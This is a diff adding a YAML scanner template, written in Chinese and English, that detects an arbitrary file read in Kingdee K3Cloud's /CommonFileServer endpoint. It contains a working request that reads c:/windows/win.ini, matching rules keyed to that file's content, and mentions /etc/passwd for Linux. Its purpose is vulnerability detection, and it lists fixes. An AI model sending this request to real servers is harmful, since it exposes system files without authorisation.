@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0522
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /CommonFileServer/c:/windows/win.ini
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 以绝对盘符路径读取 win.ini，验证文件服务是否过滤路径
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [fonts]
+      for 16-bit app support
+      [extensions]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+TagStatus: untagged
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶云星空 CommonFileServer 任意文件读取
+    Description: |-
+      金蝶云星空（K3Cloud）的 /CommonFileServer 文件服务接口未对路径做限制：
+      以盘符绝对路径（c:/windows/win.ini）即可读取服务器任意文件。
+      （**文件内容判定**）：响应命中 win.ini 特征（[fonts]/for 16-bit app support/[extensions]）
+      即判定任意文件读取成立。
+      已知边界：Linux 部署改读 /etc/passwd（本模版固定 win.ini，Linux 环境漏报）；反代规范化 .. 不影响
+      盘符路径。
+    Solution: 升级金蝶云星空到官方修复版本；CommonFileServer 路径白名单化；接口增加鉴权。
+    AffectedProducts: 金蝶云星空 K3Cloud
+  en:
+    Name: Kingdee K3Cloud CommonFileServer Arbitrary File Read
+    Description: |-
+      The /CommonFileServer file-service endpoint of Kingdee K3Cloud does not restrict paths: an
+      absolute drive-letter path (c:/windows/win.ini) reads arbitrary server files.
+      Judgment basis (**file content judgment**): win.ini signatures ([fonts] / for 16-bit app support /
+      [extensions]) in the response confirm arbitrary file read.
+      Known limitations: Linux deployments would need /etc/passwd (this template fixes win.ini — Linux misses);
+      reverse-proxy normalization of .. does not affect drive-letter paths.
+    Solution: Upgrade Kingdee K3Cloud to the official fixed version; whitelist CommonFileServer paths; add authentication.
+    AffectedProducts: Kingdee K3Cloud (金蝶云星空)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
